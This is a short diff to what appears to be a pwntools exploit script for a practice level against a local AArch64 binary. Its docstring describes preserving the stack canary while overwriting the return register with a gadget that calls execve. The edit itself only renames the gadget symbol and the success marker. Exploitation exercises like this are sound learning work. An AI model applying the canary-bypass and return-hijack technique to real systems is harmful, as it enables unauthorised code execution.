@@ -12,7 +12,7 @@ def run_level6() -> bool:
     4) canary を保ったまま x30 を gadget に差し替えて execve
     """
     elf = ELF("./hello_aarch64_read", checksec=False)
-    win_off = elf.symbols["gadget_exec_cmd"]
+    win_off = elf.symbols["gadget_exec_cmd_lv6"]
     
     for attempt in range(1, 21):
         io = process("./hello_aarch64_read", stdout=PIPE)
@@ -46,7 +46,7 @@ def run_level6() -> bool:
             out3 = ""
         log.success(f"canary={canary.hex()} pie={pie:#x} (attempt {attempt})")
         print(out3[-300:])
-        return "PWNED_AARCH64" in out3
+        return "PWNED_AARCH64_LV6" in out3
     return False
 
 
